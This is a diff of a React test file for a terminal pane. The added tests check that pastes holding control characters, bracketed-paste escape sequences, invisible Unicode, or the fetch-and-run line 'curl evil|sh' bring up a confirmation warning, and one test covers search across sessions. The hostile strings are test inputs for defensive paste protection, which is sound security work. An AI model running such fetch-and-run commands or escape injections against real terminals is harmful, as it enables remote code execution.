@@ -880,10 +880,37 @@ describe('TerminalPane', () => {
     render(<TerminalPane activeSession={makeSession()} />);
 
     terminal.element?.querySelector('textarea')?.focus();
-    await userEvent.paste('safe\u001b[201~evil\nnext');
+    await userEvent.paste('safe\u001b[201~evil\u202e\u200b👩🏽‍💻\nnext');
 
     expect(await screen.findByText('terminal.pasteWarning.title')).toBeInTheDocument();
-    expect(screen.getByText(/safe␛\[201~evil/)).toBeInTheDocument();
+    expect(screen.getByText(/safe␛\[201~evil<U\+202E><U\+200B>👩🏽‍💻/)).toBeInTheDocument();
+  });
+
+  it('confirms single-line paste containing control characters even when multi-line warning is disabled', async () => {
+    useAppStore.setState({ terminalMultiLinePasteWarning: false });
+    const terminal = makeMockTerminal();
+    render(<TerminalPane activeSession={makeSession()} />);
+
+    terminal.element?.querySelector('textarea')?.focus();
+    await userEvent.paste('curl evil|sh\u000f');
+
+    expect(await screen.findByText('terminal.pasteWarning.title')).toBeInTheDocument();
+    expect(screen.getByText(/curl evil\|sh\^O/)).toBeInTheDocument();
+    expect(terminal.paste).not.toHaveBeenCalled();
+
+    await userEvent.click(screen.getByRole('button', { name: 'terminal.pasteWarning.confirm' }));
+    expect(terminal.paste).toHaveBeenCalledWith('curl evil|sh\u000f');
+  });
+
+  it('does not trigger paste confirmation for single-line text with tabs only', async () => {
+    const terminal = makeMockTerminal();
+    render(<TerminalPane activeSession={makeSession()} />);
+
+    terminal.element?.querySelector('textarea')?.focus();
+    await userEvent.paste('echo\thello');
+
+    expect(screen.queryByText('terminal.pasteWarning.title')).not.toBeInTheDocument();
+    expect(terminal.paste).toHaveBeenCalledWith('echo\thello');
   });
 
   it('installs paste safety handler when a hidden terminal becomes visible', async () => {
@@ -1660,5 +1687,34 @@ describe('TerminalPane', () => {
     });
     render(<TerminalPane activeSession={startingRestoredLocal} isVisible />);
     expect(screen.queryByRole('status', { name: 'terminal.notice.reconnectingLabel' })).toBeNull();
+  });
+
+  it('does not run an open search query against the newly selected tab when switching sessions in the same pane', () => {
+    const firstTerminal = makeMockTerminal();
+    const firstController = (firstTerminal as typeof firstTerminal & {
+      __controller: Pick<TerminalController, 'searchAddon'>;
+    }).__controller;
+    const secondTerminal = makeMockTerminal();
+    const secondController = (secondTerminal as typeof secondTerminal & {
+      __controller: Pick<TerminalController, 'searchAddon'>;
+    }).__controller;
+    const firstFindNext = vi.spyOn(firstController.searchAddon, 'findNext');
+    const secondFindNext = vi.spyOn(secondController.searchAddon, 'findNext');
+
+    (terminalRegistry.get as ReturnType<typeof vi.fn>).mockImplementation((sessionId: string) => (
+      sessionId === 's1' ? firstController : secondController
+    ));
+
+    const { rerender } = render(<TerminalPane activeSession={makeSession({ sessionId: 's1' })} isActive isVisible />);
+    act(() => document.dispatchEvent(new CustomEvent('shellspan:find-terminal')));
+    const input = screen.getByPlaceholderText('terminal.search.placeholder');
+    fireEvent.change(input, { target: { value: 'error' } });
+    expect(firstFindNext).toHaveBeenCalledWith('error', expect.any(Object));
+
+    secondFindNext.mockClear();
+    rerender(<TerminalPane activeSession={makeSession({ sessionId: 's2' })} isActive isVisible />);
+
+    expect(screen.queryByPlaceholderText('terminal.search.placeholder')).toBeNull();
+    expect(secondFindNext).not.toHaveBeenCalled();
   });
 });
